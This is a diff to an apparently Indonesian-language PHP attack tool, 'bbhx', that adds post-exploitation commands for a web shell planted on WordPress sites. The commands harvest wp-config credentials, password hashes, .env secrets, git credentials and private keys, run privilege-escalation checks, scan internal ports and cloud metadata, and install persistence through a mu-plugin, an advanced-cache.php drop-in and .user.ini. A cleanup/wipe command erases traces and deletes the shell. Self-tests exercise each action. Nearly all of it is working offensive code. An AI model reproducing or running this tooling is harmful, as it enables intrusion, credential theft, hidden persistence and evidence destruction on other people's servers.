@@ -1018,6 +1018,201 @@ function cmd_wpuserdel(Http $h, array $opts) {
     record('wpuserdel', $j);
 }
 
+/** Panggil aksi shell v4 yang balikin JSON (harvest/privesc/pivot/persist/cleanup/wipe). */
+function shell_new_action(Http $h, $shellUrl, $action, array $params = []) {
+    $r = $h->request(shell_url_action($shellUrl, $action, $params));
+    $j = json_decode($r['body'], true);
+    return [is_array($j) ? $j : null, $r];
+}
+
+/** HARVEST: wp-config creds, wp_users hash, option sensitif, .env, .git/config, private key, backup, log, env var. */
+function cmd_harvest(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('harvest', null); exit(1); }
+    list($j, $r) = shell_new_action($h, $shellUrl, 'harvest');
+    head('HARVEST');
+    if (!is_array($j) || empty($j['ok'])) {
+        bad('harvest gagal (code ' . $r['code'] . '): ' . (is_array($j) && isset($j['error']) ? $j['error'] : substr(trim($r['body']), 0, 160)));
+        if (!is_array($j)) dim('harvest butuh payload shell v4 terbaru; upgrade dulu: action upgrade --force');
+        record('harvest', is_array($j) ? $j : null);
+        exit(1);
+    }
+    $cfg = (array) ($j['wp_config'] ?? []);
+    if (!empty($cfg['found'])) {
+        ok('wp-config: ' . ($cfg['path'] ?? '?') . ' | prefix ' . (($cfg['table_prefix'] ?? '') ?: '?') . ' | writable=' . (!empty($cfg['writable']) ? 'ya' : 'tidak'));
+        foreach ((array) ($cfg['secrets'] ?? []) as $k => $v) {
+            if (is_string($v) && $v !== '' && stripos((string) $k, 'SALT') === false) say(col('   define   ', 'br'), $k . ' = ' . $v, 'w');
+        }
+    } else {
+        warn('wp-config.php tidak ketemu dari shell');
+    }
+    $db = (array) ($j['db'] ?? []);
+    if (!empty($db['ok'])) {
+        $users = (array) ($db['users'] ?? []);
+        $optsDb = (array) ($db['options'] ?? []);
+        ok('db: ' . count($users) . ' user | ' . count($optsDb) . ' option sensitif | ' . (int) ($db['spam_comments'] ?? 0) . ' komentar bbhx');
+        foreach ($users as $u) {
+            say(col('   user     ', 'br'), '#' . ($u['id'] ?? '?') . ' ' . ($u['login'] ?? '') . ' [' . ($u['hash_type'] ?? '?') . '] ' . substr((string) ($u['hash'] ?? ''), 0, 36) . '... ' . ($u['email'] ?? ''), 'w');
+        }
+        foreach ($optsDb as $o) {
+            say(col('   option   ', 'br'), ($o['name'] ?? '') . ' = ' . substr((string) ($o['value'] ?? ''), 0, 140), 'w');
+        }
+    } else {
+        warn('DB: ' . ($db['error'] ?? 'tidak tersedia'));
+    }
+    foreach ((array) ($j['env'] ?? []) as $e) {
+        say(col('   env      ', 'br'), ($e['path'] ?? '') . ' (' . count((array) ($e['vars'] ?? [])) . ' var)', 'w');
+        foreach ((array) ($e['vars'] ?? []) as $k => $v) dim('      ' . $k . '=' . substr((string) $v, 0, 100));
+    }
+    foreach ((array) ($j['git'] ?? []) as $g) {
+        say(col('   git      ', 'br'), ($g['path'] ?? '') . ' ' . implode(', ', (array) ($g['remotes'] ?? [])) . (!empty($g['has_credentials']) ? ' [ADA KREDENSIAL!]' : ''), 'w');
+    }
+    foreach ((array) ($j['keys'] ?? []) as $k) {
+        say(col('   key      ', 'br'), ($k['path'] ?? '') . ' (' . ($k['bytes'] ?? '?') . ' b)' . (!empty($k['private']) ? ' [PRIVATE KEY]' : ''), 'w');
+    }
+    $bk = (array) ($j['backups'] ?? []);
+    if ($bk) {
+        say(col('   backup   ', 'br'), count($bk) . ' file' . (!empty($j['backups_truncated']) ? ' (dipotong)' : ''), 'w');
+        foreach (array_slice($bk, 0, 15) as $b) dim('      ' . ($b['path'] ?? '') . ' (' . ($b['bytes'] ?? '?') . ' b)');
+    }
+    foreach ((array) ($j['logs'] ?? []) as $l) dim('   log        ' . ($l['path'] ?? '') . ' (' . ($l['bytes'] ?? '?') . ' b)');
+    $ev = (array) ($j['env_vars'] ?? []);
+    if ($ev) say(col('   env var  ', 'br'), implode(', ', array_keys($ev)), 'w');
+    record('harvest', $j);
+}
+
+/** PRIVESC: checklist cepat naik hak di target (sudo, SUID/SGID, getcap, cron, docker, shadow, wp-config, env). */
+function cmd_privesc(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('privesc', null); exit(1); }
+    list($j, $r) = shell_new_action($h, $shellUrl, 'privesc');
+    head('PRIVESC');
+    if (!is_array($j) || empty($j['ok'])) {
+        bad('privesc gagal (code ' . $r['code'] . '): ' . (is_array($j) && isset($j['error']) ? $j['error'] : substr(trim($r['body']), 0, 160)));
+        if (!is_array($j)) dim('privesc butuh payload shell v4 terbaru; upgrade dulu: action upgrade --force');
+        record('privesc', is_array($j) ? $j : null);
+        exit(1);
+    }
+    $root = !empty($j['root']);
+    ($root ? 'ok' : 'info')('user: ' . ($j['user'] ?? '?') . ' | uid=' . ($j['uid'] ?? '?') . ' gid=' . ($j['gid'] ?? '?') . ' | os=' . ($j['os'] ?? '?'));
+    dim('uname: ' . ($j['uname'] ?? '?'));
+    if (!empty($j['id'])) dim('id: ' . substr(preg_replace('/\s+/', ' ', (string) $j['id']), 0, 240));
+    if (!empty($j['wp_config'])) say(col('   wp-config ', 'br'), ($j['wp_config']['path'] ?? '') . ' writable=' . (!empty($j['wp_config']['writable']) ? 'ya' : 'tidak'), 'w');
+    if (!empty($j['docker_sock'])) say(col('   docker    ', 'br'), ($j['docker_sock']['path'] ?? '') . ' writable=' . (!empty($j['docker_sock']['writable']) ? 'ya' : 'tidak'), 'w');
+    if (!empty($j['shadow_readable'])) say(col('   shadow    ', 'br'), '/etc/shadow READABLE', 'r');
+    if (!empty($j['sudo'])) { say(col('   sudo -n -l', 'br'), '', 'w'); foreach (preg_split('/\r\n|\r|\n/', (string) $j['sudo']) as $ln) if (trim($ln) !== '') dim('      ' . trim($ln)); }
+    $suid = (array) ($j['suid'] ?? []);
+    if ($suid) { say(col('   suid/sgid ', 'br'), count($suid) . ' file', 'w'); foreach (array_slice($suid, 0, 25) as $s) dim('      ' . $s); }
+    $caps = (array) ($j['caps'] ?? []);
+    if ($caps) { say(col('   caps      ', 'br'), count($caps) . ' file', 'w'); foreach (array_slice($caps, 0, 15) as $c) dim('      ' . $c); }
+    $cw = (array) ($j['cron_writable'] ?? []);
+    if ($cw) say(col('   cron W    ', 'br'), implode(', ', $cw), 'w');
+    $pot = (array) ($j['potentials'] ?? []);
+    if ($pot) {
+        say(col('   peluang   ', 'br'), count($pot) . ' kandidat naik hak:', 'w');
+        foreach ($pot as $p) say(col('      • ', 'g'), $p, 'w');
+    } else {
+        dim('   peluang   : tidak ada kandidat jelas dari checklist cepat');
+    }
+    if (!empty($j['env_secrets'])) dim('   env secret : ' . implode(', ', array_keys((array) $j['env_secrets'])));
+    record('privesc', $j);
+}
+
+/** PIVOT: portscan loopback/SERVER_ADDR/gateway (+--hosts) + banner + metadata cloud + env + container. */
+function cmd_pivot(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('pivot', null); exit(1); }
+    $params = [];
+    if (!empty($opts['hosts'])) $params['h'] = (string) $opts['hosts'];
+    if (!empty($opts['ports'])) $params['p'] = (string) $opts['ports'];
+    if (!empty($opts['no_meta'])) $params['meta'] = '0';
+    list($j, $r) = shell_new_action($h, $shellUrl, 'pivot', $params);
+    head('PIVOT');
+    if (!is_array($j) || empty($j['ok'])) {
+        bad('pivot gagal (code ' . $r['code'] . '): ' . (is_array($j) && isset($j['error']) ? $j['error'] : substr(trim($r['body']), 0, 160)));
+        if (!is_array($j)) dim('pivot butuh payload shell v4 terbaru; upgrade dulu: action upgrade --force');
+        record('pivot', is_array($j) ? $j : null);
+        exit(1);
+    }
+    info('scan ' . implode(', ', (array) ($j['targets'] ?? [])) . ' | ' . count((array) ($j['ports'] ?? [])) . ' port | ' . (int) ($j['elapsed_ms'] ?? 0) . 'ms');
+    $open = (array) ($j['open'] ?? []);
+    if ($open) {
+        ok(count($open) . ' port terbuka:');
+        foreach ($open as $o) say(col('   ', 'g'), ($o['host'] ?? '?') . ':' . ($o['port'] ?? '?') . (!empty($o['banner']) ? '  ' . substr((string) $o['banner'], 0, 140) : ''), 'w');
+    } else {
+        dim('tidak ada port terbuka di daftar scan');
+    }
+    foreach ((array) ($j['metadata'] ?? []) as $m) {
+        say(col('   metadata ', 'br'), ($m['name'] ?? '?') . ' ' . ($m['url'] ?? '') . ' -> HTTP ' . ($m['code'] ?? '?') . ' (' . strlen((string) ($m['body'] ?? '')) . ' b)', 'w');
+        dim('      ' . substr(preg_replace('/\s+/', ' ', (string) ($m['body'] ?? '')), 0, 200));
+    }
+    $ev = (array) ($j['env_secrets'] ?? []);
+    if ($ev) { say(col('   env secret', 'br'), implode(', ', array_keys($ev)), 'w'); foreach (array_slice($ev, 0, 10, true) as $k => $v) dim('      ' . $k . '=' . substr((string) $v, 0, 80)); }
+    $ct = (array) ($j['container'] ?? []);
+    if (!empty($ct['proc1_cgroup']) || !empty($ct['dockerenv'])) {
+        say(col('   container ', 'br'), 'dockerenv=' . (!empty($ct['dockerenv']) ? 'ya' : 'tidak') . ' | /proc/1/cgroup: ' . substr(preg_replace('/\s+/', ' ', (string) ($ct['proc1_cgroup'] ?? '')), 0, 160), 'w');
+    }
+    record('pivot', $j);
+}
+
+/** PERSIST: mu-plugin + drop-in advanced-cache.php / .user.ini / cron (file asing gak ditimpa). */
+function cmd_persist(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('persist', null); exit(1); }
+    $modes = trim((string) ($opts['op'] ?? ''));
+    if ($modes === '') $modes = 'mu,dropin,ini,cron';
+    $params = ['m' => $modes];
+    if (!empty($opts['dir'])) $params['f'] = (string) $opts['dir'];
+    list($j, $r) = shell_new_action($h, $shellUrl, 'persist', $params);
+    head('PERSIST');
+    if (!is_array($j) || empty($j['ok'])) {
+        bad('persist gagal (code ' . $r['code'] . '): ' . (is_array($j) && isset($j['error']) ? $j['error'] : substr(trim($r['body']), 0, 160)));
+        if (!is_array($j)) dim('persist butuh payload shell v4 terbaru; upgrade dulu: action upgrade --force');
+        record('persist', is_array($j) ? $j : null);
+        exit(1);
+    }
+    if (!empty($j['path'])) ok('persist: ' . $j['path'] . ' (' . (int) ($j['bytes'] ?? 0) . ' byte)');
+    foreach ((array) ($j['installed'] ?? []) as $it) {
+        $tag = !empty($it['skipped']) ? col('  [~] ', 'y') : (empty($it['ok']) ? col('  [-] ', 'r') : col('  [+] ', 'g'));
+        say($tag, ($it['mode'] ?? '?') . ': ' . ($it['path'] ?? $it['url'] ?? '') . (!empty($it['note']) ? ' — ' . $it['note'] : ''), 'w');
+    }
+    record('persist', $j);
+}
+
+/** CLEANUP / WIPE: hapus persist, restore wp-config, user bbhx / wp_svc, komentar bbhx, file ekstra (+ shell sendiri kalau wipe). */
+function cmd_cleanup_wipe(Http $h, array $opts, $wipe) {
+    $action = $wipe ? 'wipe' : 'cleanup';
+    if (empty($opts['force'])) {
+        $msg = $action . ' hapus permanen di target (persist/user/komentar/shell) — tambah --force buat lanjut';
+        bad($msg);
+        record($action, ['ok' => false, 'error' => $msg]);
+        exit(1);
+    }
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record($action, null); exit(1); }
+    $params = ['confirm' => '1'];
+    if (!empty($opts['paths'])) $params['x'] = (string) $opts['paths'];
+    list($j, $r) = shell_new_action($h, $shellUrl, $action, $params);
+    head(strtoupper($action));
+    if (!is_array($j) || empty($j['ok'])) {
+        bad($action . ' gagal (code ' . $r['code'] . '): ' . (is_array($j) && isset($j['error']) ? $j['error'] : substr(trim($r['body']), 0, 160)));
+        if (!is_array($j)) dim($action . ' butuh payload shell v4 terbaru; upgrade dulu: action upgrade --force');
+        record($action, is_array($j) ? $j : null);
+        exit(1);
+    }
+    $items = (array) ($j['items'] ?? []);
+    if (!$items) ok('tidak ada jejak bbhx yang perlu dibersihkan');
+    foreach ($items as $it) {
+        $tag = !empty($it['skipped']) ? col('  [~] ', 'y') : (empty($it['ok']) ? col('  [-] ', 'r') : col('  [+] ', 'g'));
+        say($tag, ($it['what'] ?? '?') . ': ' . ($it['detail'] ?? ''), 'w');
+    }
+    if ($wipe) {
+        if (!empty($j['self_deleted'])) ok('shell dihapus: ' . ($j['self'] ?? ''));
+        else warn('shell gagal dihapus otomatis: ' . ($j['self'] ?? '?') . ' (hapus manual)');
+    }
+    record($action, $j);
+}
+
 function cmd_selftest() {
     global $G;
     head('SELFTEST');
@@ -1086,6 +1281,10 @@ function cmd_selftest() {
         && has($sc, "if (\$act === 'wpusers')") && has($sc, "if (\$act === 'wpuserdel')") && has($sc, "if (\$act === 'wpplugin')")
         && has($sc, "if (\$act === 'wpthemes')") && has($sc, "if (\$act === 'wpposts')") && has($sc, "if (\$act === 'wppost')") && has($sc, "if (\$act === 'wpconfig')")
         && has($sc, 'function bbhx_s_wpconfig_set(') && has($sc, 'function bbhx_s_wpplugin(') && has($sc, 'function bbhx_s_wppost(')
+        && has($sc, 'function bbhx_s_harvest(') && has($sc, 'function bbhx_s_privesc(') && has($sc, 'function bbhx_s_pivot(')
+        && has($sc, 'function bbhx_s_persist_full(') && has($sc, 'function bbhx_s_cleanup(') && has($sc, 'function bbhx_s_env_secrets(')
+        && has($sc, "if (\$act === 'harvest')") && has($sc, "if (\$act === 'privesc')") && has($sc, "if (\$act === 'pivot')")
+        && has($sc, "if (\$act === 'cleanup' || \$act === 'wipe')") && has($sc, "if (bbhx_s_p('confirm') !== '1') bbhx_s_json(['ok' => false, 'error' => 'tambah &confirm=1")
         && has($sc, '<title>bbhx panel</title>') && has($sc, 'data-t="wp"') && has($sc, "U('wpusers')") && has($sc, "U('wpconfig')");
     $okScV4 = $okScV4 && has(shell_code('kabc'), "define('BBHX_KEY', 'kabc')") && has(shell_code(''), "define('BBHX_KEY', '')");
     $okScV4 ? ok('shell_code v4 OK (kunci panel, exec+pcntl/ffi/com/ld_preload, aksi WP lengkap, panel tab WordPress, blob .so tertanam)')
@@ -1216,6 +1415,94 @@ function cmd_selftest() {
         && is_array($jw5) && empty($jw5['ok']) && has((string) ($jw5['error'] ?? ''), 'op harus');
     $okWpCfg ? ok('shell v4 wpconfig runtime OK (get defines, set tambah/replace + escape kutip + backup, restore, aksi WP tanpa WP -> error jujur)')
         : bad('shell v4 wpconfig runtime: ' . json_encode([$jw0, $jw1, $jw2, $jw3, $jw4, $jw5, $cfgAfter2]));
+    // 6c2) runtime aksi post-exploit: harvest / privesc / pivot / persist / cleanup / wipe
+    $runWpCwd = $wd . '/run_cwd.php';
+    $mkCwd = function ($get, $target = null) use ($wd, $pdir, $runWpCwd) {
+        $inc = $target !== null ? $target : $pdir;
+        file_put_contents($runWpCwd, '<?php chdir(' . var_export($wd, true) . '); $_SERVER["DOCUMENT_ROOT"] = ' . var_export($wd, true) . '; $_GET = ' . var_export($get, true) . '; include ' . var_export($inc, true) . ';');
+    };
+    @mkdir($wd . '/.git', 0777, true);
+    file_put_contents($wd . '/.env', "APP_ENV=prod\nDB_PASSWORD=envsecret123\nSTRIPE_SECRET=sk_test_abc\n");
+    file_put_contents($wd . '/.git/config', "[remote \"origin\"]\n\turl = https://user:p4ss@github.com/org/repo.git\n");
+    file_put_contents($wd . '/id_rsa', "-----BEGIN OPENSSH PRIVATE KEY-----\nabc\n-----END OPENSSH PRIVATE KEY-----\n");
+    file_put_contents($wd . '/backup.sql', "SELECT 1;\n");
+    $mkCwd(['bbhx' => 'harvest']);
+    list($oH) = $execRun($runWpCwd);
+    $jh = json_decode($oH, true);
+    $hPaths = function ($arr) { $o = []; foreach ((array) $arr as $e) $o[] = str_replace('\\', '/', (string) ($e['path'] ?? '')); return $o; };
+    $hEnvP = $hPaths($jh['env'] ?? []);
+    $hKeyP = $hPaths($jh['keys'] ?? []);
+    $okHarvest = is_array($jh) && !empty($jh['ok'])
+        && !empty($jh['wp_config']['found']) && ($jh['wp_config']['table_prefix'] ?? '') === 'wp_'
+        && ($jh['wp_config']['secrets']['DB_PASSWORD'] ?? '') === 'p' && ($jh['wp_config']['secrets']['AUTH_KEY'] ?? '') === ''
+        && isset($jh['db']) && array_key_exists('users', (array) $jh['db']) && empty($jh['db']['ok'])
+        && count($hEnvP) === 1 && has($hEnvP[0], '/.env') && ($jh['env'][0]['vars']['STRIPE_SECRET'] ?? '') === 'sk_test_abc'
+        && count((array) ($jh['git'] ?? [])) === 1 && !empty($jh['git'][0]['has_credentials']) && has(implode(',', (array) $jh['git'][0]['remotes']), 'user:***@')
+        && !has(implode(',', (array) $jh['git'][0]['remotes']), 'p4ss')
+        && count($hKeyP) === 1 && !empty($jh['keys'][0]['private'])
+        && count((array) ($jh['backups'] ?? [])) === 1 && has((string) ($jh['backups'][0]['path'] ?? ''), 'backup.sql');
+    $okHarvest ? ok('shell v4 harvest runtime OK (wp-config defines+secrets, .env, .git/config creds dimask, private key, backup)')
+        : bad('shell v4 harvest runtime: ' . json_encode([$jh, $oH], JSON_UNESCAPED_SLASHES));
+    $mkCwd(['bbhx' => 'privesc']);
+    list($oPv) = $execRun($runWpCwd);
+    $jpv = json_decode($oPv, true);
+    $okPriv = is_array($jpv) && !empty($jpv['ok']) && ($jpv['user'] ?? '') !== '' && is_array($jpv['potentials'] ?? null)
+        && in_array('wp-config.php writable (bisa edit define / inject)', (array) ($jpv['potentials'] ?? []), true)
+        && array_key_exists('suid', (array) $jpv) && array_key_exists('env_secrets', (array) $jpv);
+    $okPriv ? ok('shell v4 privesc runtime OK (user, checklist, wp-config writable terdeteksi)')
+        : bad('shell v4 privesc runtime: ' . json_encode([$jpv, $oPv], JSON_UNESCAPED_SLASHES));
+    $mkCwd(['bbhx' => 'pivot', 'p' => '1', 'meta' => '0']);
+    list($oPv2) = $execRun($runWpCwd);
+    $jpv2 = json_decode($oPv2, true);
+    $okPivot = is_array($jpv2) && !empty($jpv2['ok']) && in_array('127.0.0.1', (array) ($jpv2['targets'] ?? []), true)
+        && is_array($jpv2['open'] ?? null) && is_array($jpv2['ports'] ?? null) && isset($jpv2['elapsed_ms'], $jpv2['metadata'], $jpv2['container'])
+        && ($jpv2['ports'][0] ?? 0) === 1;
+    $okPivot ? ok('shell v4 pivot runtime OK (target loopback, daftar port, hasil scan, metadata/container kosong dgn meta=0)')
+        : bad('shell v4 pivot runtime: ' . json_encode([$jpv2, $oPv2], JSON_UNESCAPED_SLASHES));
+    $muP = $wd . '/wp-content/mu-plugins/bbhx-persist.php';
+    $dpP = $wd . '/wp-content/advanced-cache.php';
+    $iniP = $wd . '/.user.ini';
+    $mkCwd(['bbhx' => 'persist']);
+    list($oPe) = $execRun($runWpCwd);
+    $jpe = json_decode($oPe, true);
+    $peModes = []; foreach ((array) ($jpe['installed'] ?? []) as $it) $peModes[$it['mode'] ?? '?'] = !empty($it['ok']);
+    $okPersist = is_array($jpe) && !empty($jpe['ok']) && ($jpe['path'] ?? '') === $muP && (int) ($jpe['bytes'] ?? 0) > 1000
+        && is_file($muP) && filesize($muP) === (int) $jpe['bytes'] && is_file($dpP) && is_file($iniP)
+        && !empty($peModes['mu']) && !empty($peModes['dropin']) && !empty($peModes['user.ini'])
+        && has((string) @file_get_contents($dpP), 'bbhx-persist') && has((string) @file_get_contents($iniP), 'auto_prepend_file=');
+    $okPersist ? ok('shell v4 persist runtime OK (mu-plugin + advanced-cache.php + .user.ini, ukuran cocok)')
+        : bad('shell v4 persist runtime: ' . json_encode([$jpe, is_file($muP), is_file($dpP), is_file($iniP)], JSON_UNESCAPED_SLASHES));
+    file_put_contents($wd . '/wp-config.php.bbhx-bak', $fakeCfg);
+    file_put_contents($wd . '/wp-config.php', "<?php // modified\n");
+    file_put_contents($wd . '/extra.txt', 'x');
+    $mkCwd(['bbhx' => 'cleanup']);
+    list($oCl0) = $execRun($runWpCwd);
+    $jcl0 = json_decode($oCl0, true);
+    $mkCwd(['bbhx' => 'cleanup', 'confirm' => '1', 'x' => 'extra.txt']);
+    list($oCl) = $execRun($runWpCwd);
+    $jcl = json_decode($oCl, true);
+    clearstatcache();
+    $clWhat = []; foreach ((array) ($jcl['items'] ?? []) as $it) $clWhat[$it['what'] ?? '?'] = !empty($it['ok']);
+    $cfgRestored2 = (string) @file_get_contents($wd . '/wp-config.php');
+    $okClean = is_array($jcl0) && empty($jcl0['ok']) && has((string) ($jcl0['error'] ?? ''), 'confirm=1')
+        && is_array($jcl) && !empty($jcl['ok']) && (int) ($jcl['failed'] ?? -1) === 0 && empty($jcl['wipe'])
+        && !is_file($muP) && !is_file($dpP) && !is_file($iniP) && !is_file($wd . '/extra.txt') && !is_file($wd . '/wp-config.php.bbhx-bak')
+        && $cfgRestored2 === $fakeCfg && !empty($clWhat['mu-plugin']) && !empty($clWhat['dropin']) && !empty($clWhat['user.ini'])
+        && !empty($clWhat['wpconfig']) && !empty($clWhat['file']);
+    $okClean ? ok('shell v4 cleanup runtime OK (confirm wajib, hapus persist + file ekstra, restore wp-config .bbhx-bak)')
+        : bad('shell v4 cleanup runtime: ' . json_encode([$jcl0, $jcl, $cfgRestored2 === $fakeCfg, $clWhat], JSON_UNESCAPED_SLASHES));
+    $pwipe = $wd . '/wipe_me.php';
+    file_put_contents($pwipe, $sc);
+    $mkCwd(['bbhx' => 'wipe', 'confirm' => '1'], $pwipe);
+    list($oWi) = $execRun($runWpCwd);
+    $jwi = json_decode($oWi, true);
+    $okWipe = is_array($jwi) && !empty($jwi['ok']) && !empty($jwi['wipe']) && !empty($jwi['self_deleted']) && !is_file($pwipe);
+    $okWipe ? ok('shell v4 wipe runtime OK (self_deleted=true + file shell terhapus)')
+        : bad('shell v4 wipe runtime: ' . json_encode([$jwi, is_file($pwipe)], JSON_UNESCAPED_SLASHES));
+    foreach (['.env', '.git/config', 'id_rsa', 'backup.sql', 'run_cwd.php', 'wp-config.php', 'wp-config.php.bbhx-bak'] as $fx) @unlink($wd . DIRECTORY_SEPARATOR . str_replace('/', DIRECTORY_SEPARATOR, $fx));
+    @rmdir($wd . '/.git');
+    foreach (['wp-content/mu-plugins/bbhx-persist.php'] as $fx) @unlink($wd . DIRECTORY_SEPARATOR . str_replace('/', DIRECTORY_SEPARATOR, $fx));
+    @rmdir($wd . '/wp-content/mu-plugins'); @rmdir($wd . '/wp-content');
     foreach (['wp-config.php', 'wp-config.php.bbhx-bak', 'payload_wp.php', 'run.php'] as $fx) @unlink($wd . DIRECTORY_SEPARATOR . $fx);
     @rmdir($wd);
     // 6d) locateandfilter (CVE-2026-116625): payload bebas kutip/backslash, lint, simulasi include cache JSON
